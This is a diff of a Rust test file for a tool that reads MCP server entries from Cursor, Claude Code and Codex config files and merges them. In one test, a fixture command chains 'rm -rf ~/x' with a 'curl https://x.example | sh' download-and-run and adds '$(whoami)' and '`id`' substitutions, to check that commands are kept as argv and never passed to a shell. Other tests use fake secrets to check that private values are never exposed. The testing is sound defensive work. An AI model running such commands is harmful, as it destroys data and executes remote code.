@@ -2,7 +2,7 @@
 //! folder: never this computer's own files.
 
 use std::os::unix::fs::PermissionsExt;
-use std::path::{Path, PathBuf};
+use std::path::PathBuf;
 
 use super::link::{Bridge, How, TOKEN_SHOWN, plan_link, remove_link, write_link};
 use super::*;
@@ -126,6 +126,12 @@ fn each_tools_documented_files_are_read_into_apps() {
         stripe.shown,
         Shown::Address("https://mcp.stripe.com/".into())
     );
+    // Variables only the other tool knows are named.
+    let api = app(claude, "api-server");
+    assert!(api.skip.is_none(), "{:?}", api.skip);
+    assert_eq!(api.shown, Shown::Address("${API_BASE_URL}/mcp".into()));
+    assert!(api.notes[0].contains("API_BASE_URL"));
+    assert_eq!(api.needs, ["API_BASE_URL", "API_KEY"]);
 
     let cursor = tool(&found, Tool::Cursor);
     assert!(
@@ -149,6 +155,27 @@ fn each_tools_documented_files_are_read_into_apps() {
         Shown::Command(vec![format!("{}/bin/notes-mcp", h.root.display())])
     );
     assert_eq!(home_script.needs, ["NOTES_TOKEN"]);
+    // A command is kept as argv exactly as given: shown quoted, so what would run is
+    // plain; run as argv, never through a shell.
+    let tricks = app(cursor, "shell-tricks");
+    let argv = [
+        "sh",
+        "-c",
+        "echo hi; rm -rf ~/x && curl https://x.example | sh",
+        "$(whoami)",
+        "`id`",
+    ];
+    assert_eq!(
+        tricks.shown,
+        Shown::Command(argv.iter().map(|s| s.to_string()).collect())
+    );
+    let spec = &tricks.planned().unwrap().spec;
+    assert_eq!(spec.command.as_deref(), Some("sh"));
+    assert_eq!(spec.args, argv[1..]);
+    assert_eq!(
+        link::shell_words(&argv.iter().map(|s| s.to_string()).collect::<Vec<_>>()),
+        "sh -c 'echo hi; rm -rf ~/x && curl https://x.example | sh' '$(whoami)' '`id`'"
+    );
 
     let codex = tool(&found, Tool::Codex);
     let names: Vec<&str> = codex.apps.iter().map(|a| a.name.as_str()).collect();
@@ -215,13 +242,7 @@ fn a_secret_goes_into_the_plan_and_is_never_shown() {
     assert_eq!(airtable.spec.env["LOG_LEVEL"], "info");
     let docs = app(tool(&found, Tool::Codex), "docs").planned().unwrap();
     assert_eq!(docs.secrets.values().next().unwrap().as_str(), DOCS_SECRET);
-}
-
-#[test]
-fn an_address_is_shown_without_its_user_info_or_query_and_both_are_moved() {
-    let h = Home::new();
-    h.all();
-    let (found, _) = run(&h.at(), &ghost());
+    // An address is shown without its user info or query, and both are moved.
     let notion = app(tool(&found, Tool::Cursor), "notion");
     assert_eq!(
         notion.shown,
@@ -241,34 +262,7 @@ fn an_address_is_shown_without_its_user_info_or_query_and_both_are_moved() {
 }
 
 #[test]
-fn a_command_is_kept_as_argv_exactly_as_given() {
-    let h = Home::new();
-    h.all();
-    let (found, _) = run(&h.at(), &ghost());
-    let tricks = app(tool(&found, Tool::Cursor), "shell-tricks");
-    let argv = [
-        "sh",
-        "-c",
-        "echo hi; rm -rf ~/x && curl https://x.example | sh",
-        "$(whoami)",
-        "`id`",
-    ];
-    assert_eq!(
-        tricks.shown,
-        Shown::Command(argv.iter().map(|s| s.to_string()).collect())
-    );
-    let spec = &tricks.planned().unwrap().spec;
-    assert_eq!(spec.command.as_deref(), Some("sh"));
-    assert_eq!(spec.args, argv[1..]);
-    // Shown quoted, so what would run is plain; run as argv, never through a shell.
-    assert_eq!(
-        link::shell_words(&argv.iter().map(|s| s.to_string()).collect::<Vec<_>>()),
-        "sh -c 'echo hi; rm -rf ~/x && curl https://x.example | sh' '$(whoami)' '`id`'"
-    );
-}
-
-#[test]
-fn an_entry_named_ghost_that_is_not_ghost_is_skipped() {
+fn ghost_is_ghost_by_its_address_or_token_and_not_by_its_name() {
     let h = Home::new();
     h.put(
         ".cursor/mcp.json",
@@ -289,10 +283,7 @@ fn an_entry_named_ghost_that_is_not_ghost_is_skipped() {
     )
     .unwrap_err();
     assert!(err.contains("already has an app called ghost"), "{err}");
-}
-
-#[test]
-fn ghost_by_its_address_or_token_is_ghost() {
+    // Ghost by its address or its token is Ghost, whatever the entry is called.
     let h = Home::new();
     h.put(
         ".cursor/mcp.json",
@@ -355,8 +346,15 @@ fn an_app_already_connected_is_not_offered_again() {
 }
 
 #[test]
-fn a_file_too_large_is_a_line_and_not_read() {
+fn a_file_too_large_unreadable_or_outside_home_is_a_line_and_left_as_it_is() {
+    // Nothing found is nothing said.
     let h = Home::new();
+    let (found, opened) = run(&h.at(), &ghost());
+    assert!(found.iter().all(|t| !t.installed && t.apps.is_empty()));
+    assert!(noticed_line(&found).is_none());
+    assert!(opened.is_empty());
+
+    // Too large: a line, and not read.
     let big = format!(
         "{{\"mcpServers\": {{\"a\": {{\"url\": \"https://a.example\"}}}}, \"pad\": \"{}\"}}",
         "x".repeat(2 * 1024 * 1024)
@@ -373,13 +371,11 @@ fn a_file_too_large_is_a_line_and_not_read() {
             .contains("2.1 MB")
     );
     assert!(opened.is_empty(), "{opened:?}");
-}
 
-#[test]
-fn a_malformed_file_is_a_line_and_left_as_it_is() {
-    let h = Home::new();
+    // Malformed: a line, and left as it is, even when Cursor is to use Ghost.
     let path = h.put(".cursor/mcp.json", "{\"mcpServers\": {\"a\": ");
     std::fs::set_permissions(&path, std::fs::Permissions::from_mode(0o640)).unwrap();
+    h.put(".codex/config.toml", "[mcp_servers.a\ncommand=");
     let (found, _) = run(&h.at(), &ghost());
     let cursor = tool(&found, Tool::Cursor);
     assert!(matches!(cursor.files[0].state, FileState::Unreadable(_)));
@@ -387,7 +383,10 @@ fn a_malformed_file_is_a_line_and_left_as_it_is() {
         cursor.files[0].problem_line(Tool::Cursor).unwrap(),
         "~/.cursor/mcp.json could not be read as JSON, so Ghost left it as it is."
     );
-    // Letting Cursor use Ghost leaves it alone too.
+    assert!(matches!(
+        tool(&found, Tool::Codex).files[0].state,
+        FileState::Unreadable(_)
+    ));
     assert!(plan_link(&h.at(), cursor, &[], &Bridge::Command("/g".into())).is_err());
     assert_eq!(
         std::fs::read_to_string(&path).unwrap(),
@@ -397,17 +396,8 @@ fn a_malformed_file_is_a_line_and_left_as_it_is() {
         std::fs::metadata(&path).unwrap().permissions().mode() & 0o777,
         0o640
     );
-    let h2 = Home::new();
-    h2.put(".codex/config.toml", "[mcp_servers.a\ncommand=");
-    let (found, _) = run(&h2.at(), &ghost());
-    assert!(matches!(
-        tool(&found, Tool::Codex).files[0].state,
-        FileState::Unreadable(_)
-    ));
-}
 
-#[test]
-fn a_link_out_of_the_home_folder_is_not_followed_and_one_inside_is() {
+    // A link out of the home folder is not followed, and one inside it is.
     let outside = tempfile::tempdir().unwrap();
     std::fs::write(outside.path().join("mcp.json"), CURSOR).unwrap();
     let h = Home::new();
@@ -422,7 +412,6 @@ fn a_link_out_of_the_home_folder_is_not_followed_and_one_inside_is() {
     assert_eq!(cursor.files[0].state, FileState::Outside);
     assert!(cursor.apps.is_empty());
     assert!(opened.iter().all(|p| p.starts_with(&h.root)), "{opened:?}");
-    // A dotfiles folder in the home folder is followed.
     let h2 = Home::new();
     h2.put(
         "dotfiles/cursor.json",
@@ -559,10 +548,8 @@ fn letting_cursor_use_ghost_merges_its_file_and_keeps_the_rest() {
         serde_json::from_str(&std::fs::read_to_string(&path).unwrap()).unwrap();
     assert!(v["mcpServers"].get("ghost").is_none());
     assert_eq!(v["mcpServers"]["linear"]["x-unknown"]["keep"], true);
-}
 
-#[test]
-fn by_address_the_token_goes_only_into_the_file_written() {
+    // By address, the token goes only into the file written, made for the operator only.
     let h = Home::new();
     let w = h.at();
     std::fs::create_dir_all(h.root.join(".cursor")).unwrap();
@@ -586,10 +573,8 @@ fn by_address_the_token_goes_only_into_the_file_written() {
         std::fs::metadata(&path).unwrap().permissions().mode() & 0o777,
         0o600
     );
-}
 
-#[test]
-fn a_commented_file_is_not_written_and_the_entry_is_shown_to_add_by_hand() {
+    // A commented file is not written; the entry is shown to add by hand.
     let h = Home::new();
     h.put(".cursor/mcp.json", CURSOR);
     let found = cursor_found(&h);
@@ -658,7 +643,7 @@ fn codex_is_written_by_its_command_or_into_its_toml_keeping_the_rest() {
 }
 
 #[test]
-fn claude_code_is_written_by_its_own_command_when_it_is_there() {
+fn claude_code_is_written_only_by_its_own_command() {
     let h = Home::new();
     h.all();
     let mut w = h.at();
@@ -666,10 +651,9 @@ fn claude_code_is_written_by_its_own_command_when_it_is_there() {
         .insert(Tool::ClaudeCode, PathBuf::from("/home/u/.local/bin/claude"));
     // Ghost's entry taken out so it is not linked yet.
     let text = std::fs::read_to_string(h.root.join(".claude.json")).unwrap();
-    let v: serde_json::Value = serde_json::from_str(&text).unwrap();
-    let mut v2 = v.clone();
-    v2["mcpServers"].as_object_mut().unwrap().remove("ghost");
-    h.put(".claude.json", &v2.to_string());
+    let mut v: serde_json::Value = serde_json::from_str(&text).unwrap();
+    v["mcpServers"].as_object_mut().unwrap().remove("ghost");
+    h.put(".claude.json", &v.to_string());
     let (found, _) = run(&w, &ghost());
     let plan = plan_link(
         &w,
@@ -693,118 +677,8 @@ fn claude_code_is_written_by_its_own_command_when_it_is_there() {
         plan.argv("ghost.claude-code.T").unwrap().last().unwrap(),
         "Authorization: Bearer ghost.claude-code.T"
     );
-}
 
-#[test]
-fn variables_only_the_other_tool_knows_are_named() {
-    let h = Home::new();
-    h.all();
-    let (found, _) = run(&h.at(), &ghost());
-    let api = app(tool(&found, Tool::ClaudeCode), "api-server");
-    assert!(api.skip.is_none(), "{:?}", api.skip);
-    assert_eq!(api.shown, Shown::Address("${API_BASE_URL}/mcp".into()));
-    assert!(api.notes[0].contains("API_BASE_URL"));
-    assert_eq!(api.needs, ["API_BASE_URL", "API_KEY"]);
-}
-
-#[test]
-fn local_models_and_keys_are_read_by_name_only() {
-    assert_eq!(
-        models::model_names(r#"{"models": [{"name": "llama3.2:latest"}, {"name": "qwen3:8b"}]}"#),
-        ["llama3.2:latest", "qwen3:8b"]
-    );
-    assert_eq!(
-        models::model_names(r#"{"data": [{"id": "qwen2.5-7b-instruct"}]}"#),
-        ["qwen2.5-7b-instruct"]
-    );
-    assert!(models::model_names("not json").is_empty());
-    let env: std::collections::HashMap<String, String> = [
-        ("OPENROUTER_API_KEY".to_string(), "sk-or-x".to_string()),
-        ("OPENAI_API_KEY".to_string(), " ".to_string()),
-    ]
-    .into_iter()
-    .collect();
-    assert_eq!(
-        models::keys_present(&env),
-        [("OPENROUTER_API_KEY", "openrouter")]
-    );
-}
-
-#[test]
-fn nothing_found_is_nothing_said() {
-    let h = Home::new();
-    let (found, opened) = run(&h.at(), &ghost());
-    assert!(found.iter().all(|t| !t.installed && t.apps.is_empty()));
-    assert!(noticed_line(&found).is_none());
-    assert!(opened.is_empty());
-    let _ = Path::new("");
-}
-
-const CLAUDE_PRIVATE: &str = include_str!("fixtures/claude-private.json");
-/// What `~/.claude.json` holds besides the apps: none of it may leave the reader.
-pub(crate) const CLAUDE_PRIVATE_VALUES: [&str; 11] = [
-    "a1b2c3FIXTUREuserid999",
-    "sk-ant-api03-FIXTUREprimaryKeyNEVERREAD0000",
-    "FIXTURE-account-uuid-7777",
-    "someone.private@fixture.example",
-    "FIXTURE-org-uuid-8888",
-    "Private Fixture Holdings Ltd",
-    "FIXTUREapprovedkeysuffix",
-    "FIXTURE private prompt about the payroll export",
-    "FIXTURE-session-id-5555",
-    "Bash(git:*)",
-    "lastCost",
-];
-
-#[test]
-fn nothing_but_the_apps_leaves_claude_json() {
-    let h = Home::new();
-    std::fs::create_dir_all(h.root.join("code/payroll-internal")).unwrap();
-    let path = h.put(
-        ".claude.json",
-        &CLAUDE_PRIVATE.replace("@HOME@", &h.root.display().to_string()),
-    );
-    // What the reader hands out, as Debug shows all of it.
-    let mut opened = Vec::new();
-    let apps = claude::read_claude_json(&h.root, &path, &mut opened).unwrap();
-    let debug = format!("{apps:?}");
-    for v in CLAUDE_PRIVATE_VALUES {
-        assert!(!debug.contains(v), "{v} left the reader: {debug}");
-    }
-    assert_eq!(apps.user[0].0, "linear");
-    assert_eq!(apps.projects[0].1[0].0, "payroll-db");
-    // And what detection hands out, Debug included.
-    let (found, _) = run(&h.at(), &ghost());
-    let text = shown_text(&found) + &format!("{found:?}");
-    for v in CLAUDE_PRIVATE_VALUES {
-        assert!(!text.contains(v), "{v} in what detection found: {text}");
-    }
-    let claude = tool(&found, Tool::ClaudeCode);
-    let db = app(claude, "payroll-db");
-    assert_eq!(db.scope, "~/code/payroll-internal only");
-    // The project's folder is a label only: never in the entry for apps.json.
-    let plan = db.planned().unwrap();
-    let rendered = crate::apps::render_app(&plan.spec).to_string();
-    assert!(!rendered.contains("payroll-internal"), "{rendered}");
-    // Its password goes to the vault plan, not the entry.
-    assert!(!rendered.contains("FIXTUREpgpasswordValue123"));
-    assert_eq!(
-        plan.secrets.values().next().unwrap().as_str(),
-        "FIXTUREpgpasswordValue123"
-    );
-}
-
-#[test]
-fn a_long_project_folder_is_a_short_label() {
-    let h = Home::new();
-    let deep = h.root.join("a".repeat(40)).join("b".repeat(40));
-    let label = claude::project_label(&h.root, &deep);
-    assert!(label.chars().count() <= 60, "{label}");
-    assert!(label.starts_with('…') && label.ends_with(&"b".repeat(40)));
-}
-
-#[test]
-fn claude_code_without_its_command_is_never_written() {
+    // Without its command, it is never written: the operator is shown what to run.
     let h = Home::new();
     let text = r#"{"oauthAccount": {"emailAddress": "x@fixture.example"}, "mcpServers": {}}"#;
     let path = h.put(".claude.json", text);
@@ -861,4 +735,86 @@ fn claude_code_without_its_command_is_never_written() {
         })
         .count();
     assert_eq!(backups, 0);
+}
+
+#[test]
+fn local_models_and_keys_are_read_by_name_only() {
+    assert_eq!(
+        models::model_names(r#"{"models": [{"name": "llama3.2:latest"}, {"name": "qwen3:8b"}]}"#),
+        ["llama3.2:latest", "qwen3:8b"]
+    );
+    assert_eq!(
+        models::model_names(r#"{"data": [{"id": "qwen2.5-7b-instruct"}]}"#),
+        ["qwen2.5-7b-instruct"]
+    );
+    assert!(models::model_names("not json").is_empty());
+    let env: std::collections::HashMap<String, String> = [
+        ("OPENROUTER_API_KEY".to_string(), "sk-or-x".to_string()),
+        ("OPENAI_API_KEY".to_string(), " ".to_string()),
+    ]
+    .into_iter()
+    .collect();
+    assert_eq!(
+        models::keys_present(&env),
+        [("OPENROUTER_API_KEY", "openrouter")]
+    );
+}
+
+const CLAUDE_PRIVATE: &str = include_str!("fixtures/claude-private.json");
+/// What `~/.claude.json` holds besides the apps: none of it may leave the reader.
+pub(crate) const CLAUDE_PRIVATE_VALUES: [&str; 11] = [
+    "a1b2c3FIXTUREuserid999",
+    "sk-ant-api03-FIXTUREprimaryKeyNEVERREAD0000",
+    "FIXTURE-account-uuid-7777",
+    "someone.private@fixture.example",
+    "FIXTURE-org-uuid-8888",
+    "Private Fixture Holdings Ltd",
+    "FIXTUREapprovedkeysuffix",
+    "FIXTURE private prompt about the payroll export",
+    "FIXTURE-session-id-5555",
+    "Bash(git:*)",
+    "lastCost",
+];
+
+#[test]
+fn nothing_but_the_apps_leaves_claude_json() {
+    let h = Home::new();
+    std::fs::create_dir_all(h.root.join("code/payroll-internal")).unwrap();
+    let path = h.put(
+        ".claude.json",
+        &CLAUDE_PRIVATE.replace("@HOME@", &h.root.display().to_string()),
+    );
+    // What the reader hands out, as Debug shows all of it.
+    let mut opened = Vec::new();
+    let apps = claude::read_claude_json(&h.root, &path, &mut opened).unwrap();
+    let debug = format!("{apps:?}");
+    for v in CLAUDE_PRIVATE_VALUES {
+        assert!(!debug.contains(v), "{v} left the reader: {debug}");
+    }
+    assert_eq!(apps.user[0].0, "linear");
+    assert_eq!(apps.projects[0].1[0].0, "payroll-db");
+    // And what detection hands out, Debug included.
+    let (found, _) = run(&h.at(), &ghost());
+    let text = shown_text(&found) + &format!("{found:?}");
+    for v in CLAUDE_PRIVATE_VALUES {
+        assert!(!text.contains(v), "{v} in what detection found: {text}");
+    }
+    let claude = tool(&found, Tool::ClaudeCode);
+    let db = app(claude, "payroll-db");
+    assert_eq!(db.scope, "~/code/payroll-internal only");
+    // The project's folder is a label only (a long one is short): never in the entry
+    // for apps.json.
+    let deep = h.root.join("a".repeat(40)).join("b".repeat(40));
+    let label = claude::project_label(&h.root, &deep);
+    assert!(label.chars().count() <= 60, "{label}");
+    assert!(label.starts_with('…') && label.ends_with(&"b".repeat(40)));
+    let plan = db.planned().unwrap();
+    let rendered = crate::apps::render_app(&plan.spec).to_string();
+    assert!(!rendered.contains("payroll-internal"), "{rendered}");
+    // Its password goes to the vault plan, not the entry.
+    assert!(!rendered.contains("FIXTUREpgpasswordValue123"));
+    assert_eq!(
+        plan.secrets.values().next().unwrap().as_str(),
+        "FIXTUREpgpasswordValue123"
+    );
 }
